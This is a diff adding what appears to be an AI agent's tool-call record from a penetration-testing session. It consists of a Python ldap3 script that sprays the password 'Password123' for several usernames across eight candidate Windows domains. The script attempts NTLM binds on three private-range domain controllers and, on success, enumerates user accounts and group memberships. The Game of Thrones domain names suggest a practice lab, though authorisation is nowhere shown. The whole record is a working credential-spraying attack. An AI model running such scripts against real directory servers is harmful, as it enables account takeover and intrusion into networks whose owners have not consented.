@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: adjust_todolist
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","directly_call_expectations":"~60s, 短名 NTLM bind 找出 .22/.23 真实所属域","directly_call_identifier":"ldap_ntlm_bind_shortname_domain_discovery","directly_call_tool_name":"bash","directly_call_tool_params":{"command":"python3 - \u003c\u003c'PYEOF'\nimport os, sys\nos.environ['OPENSSL_CONF'] = '/dev/null'\nfrom ldap3 import Server, Connection, ALL, NTLM, SUBTREE\nfrom ldap3.core.exceptions import LDAPBindError, LDAPSocketOpenError\n\n# 短名(NETBIOS)尝试找出 .22/.23 真实所属域, 并对每个候选域做 LDAP NTLM bind\n# 候选 NETBIOS 名: SEVENKINGDOMS / NORTH / ESSOS / CASTELBLACK / BRAAVOS / KINGSLANDING / WINTERFELL / MEEREEN\n\nDOMAIN_CANDIDATES = ['SEVENKINGDOMS', 'NORTH', 'ESSOS', 'CASTELBLACK', 'BRAAVOS',\n                     'KINGSLANDING', 'WINTERFELL', 'MEEREEN']\n\nCREDS = [\n    ('admin', 'Password123'),\n    ('tyrion.lannister', 'Password123'),\n    ('daenerys.targaryen', 'Password123'),\n    ('jon.snow', 'Password123'),\n    ('arya.stark', 'Password123'),\n]\n\nDCS = ['192.168.56.10', '192.168.56.11', '192.168.56.12']\n\nprint('=== LDAP NTLM bind with short NETBIOS domain ===')\nfor dc in DCS:\n    for user, pwd in CREDS:\n        for dom in DOMAIN_CANDIDATES:\n            try:\n                s = Server(f'ldap://{dc}:389', get_info=ALL, connect_timeout=4)\n                c = Connection(s, user=f'{dom}\\\\{user}', password=pwd, authentication=NTLM, auto_bind=True, receive_timeout=6)\n                if c.bound:\n                    print(f'  *** SUCCESS: {dom}\\\\{user}@{dc} -\u003e rootDSE.serverName={s.info.server_name if s.info else \"?\"}, namingContext={s.info.naming_contexts if s.info else \"?\"}')\n                    # 尝试简单查询一个已知对象确认深度权限\n                    try:\n                        c.search(search_base=s.info.naming_contexts[0] if s.info and s.info.naming_contexts else 'DC=' + dom + ',DC=local',\n                                 search_filter='(objectClass=user)', search_scope=SUBTREE, attributes=['sAMAccountName','memberOf','userAccountControl'], size_limit=3)\n                        print(f'    query result entries={len(c.entries)} sample={[str(e.sAMAccountName) for e in c.entries[:3]]}')\n                    except Exception as qe:\n                        print(f'    search ERR: {str(qe)[:80]}')\n                    c.unbind()\n                    break  # 该凭据在该 DC 上找到域归属, 跳出 dom 循环\n            except LDAPBindError as e:\n                pass\n            except LDAPSocketOpenError:\n                break  # 端口不可达, 跳到下个 DC\n            except Exception as e:\n                pass\nPYEOF","shell":"","timeout":90}}
+```
+
